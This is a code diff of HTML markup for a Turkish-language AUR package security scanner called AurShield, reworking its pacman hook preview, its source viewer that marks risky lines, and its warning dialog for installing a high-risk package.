               <div style="display:flex;justify-content:space-between;align-items:center;">
-                <strong class="mono" style="font-size:12px;">/etc/pacman.d/hooks/00-aurshield.hook</strong>
+                <span style="font-size:12.5px;color:var(--muted);">/etc/pacman.d/hooks/00-aurshield.hook</span>
                 <button id="copy-hook-btn" type="button" class="btn btn-sm" data-i18n="copyBtn">Kopyala</button>
               </div>
-              <pre id="hook-preview" class="code-block"></pre>
+              <pre id="hook-preview" class="code-box"></pre>
+              <div id="hook-install-cmd" class="code-box"></div>
             </div>
-          </div>
+          </details>
         </div>
-      </div>
+      </section>
     </main>
   </div>
 
-  <!-- Native Modal: Source Code Inspector -->
+  <!-- Native Modal: Advanced Source Viewer -->
   <dialog id="source-dialog" closedby="any" aria-labelledby="source-dialog-title">
-    <div class="dialog-body">
+    <div class="dialog-inner">
       <div style="display:flex;justify-content:space-between;align-items:center;gap:10px;">
-        <h1 id="source-dialog-title" class="mono" style="margin:0;font-size:14px;">PKGBUILD</h1>
+        <div>
+          <h1 id="source-dialog-title" style="margin:0;font-size:15px;">Kurulum Kaynak Dosyaları</h1>
+          <p style="margin:2px 0 0;font-size:12px;color:var(--muted);" data-i18n="flaggedLinesNote">Riskli bulunan satırlar kırmızı ile işaretlenir.</p>
+        </div>
         <form method="dialog">
-          <button value="close" class="btn btn-sm">Esc</button>
+          <button value="close" class="btn btn-sm">Kapat</button>
         </form>
       </div>
-      <div id="source-lines" class="source-lines"></div>
+      <div id="source-lines" class="source-viewer"></div>
     </div>
   </dialog>
 
   <!-- Native Modal: Risky Install Confirmation -->
   <dialog id="risk-confirm-dialog" closedby="any" aria-labelledby="risk-confirm-title">
-    <div class="dialog-body">
-      <h1 id="risk-confirm-title" style="margin:0;font-size:15px;color:var(--error);" data-i18n="riskConfirmTitle">Yüksek Riskli Paket Uyarısı</h1>
-      <p id="risk-confirm-body" class="muted" style="margin:0;font-size:13px;" data-i18n="riskConfirmBody">
-        Bu pakette ciddi güvenlik bulguları tespit edildi. Yine de terminalde kurulumu başlatmak istiyor musunuz?
+    <div class="dialog-inner">
+      <h1 id="risk-confirm-title" style="margin:0;font-size:17px;color:var(--error);" data-i18n="riskConfirmTitle">Bu Uygulamayı Kurmanız Önerilmez</h1>
+      <p style="margin:0;font-size:13.5px;color:var(--fg-soft);" data-i18n="riskConfirmBody">
+        AurShield bu uygulamada bilgisayarınıza veya hesaplarınıza zarar verebilecek ciddi tehditler tespit etti. Yine de devam etmek istediğinize emin misiniz?
       </p>
-      <form method="dialog" style="display:flex;justify-content:flex-end;gap:8px;">
-        <button value="cancel" autofocus class="btn btn-primary btn-sm" data-i18n="cancelSafe">İptal Et (Güvende Kal)</button>
-        <button value="proceed" class="btn btn-sm tint-error" data-i18n="proceedRisky">Riski Bilerek Devam Et</button>
+      <form method="dialog" style="display:flex;justify-content:flex-end;gap:10px;">
+        <button value="cancel" autofocus class="btn btn-primary" data-i18n="cancelSafe">Vazgeç ve Güvende Kal</button>
+        <button value="proceed" class="btn btn-danger" data-i18n="proceedRisky">Riski Bilerek Kur</button>
       </form>
     </div>
   </dialog>
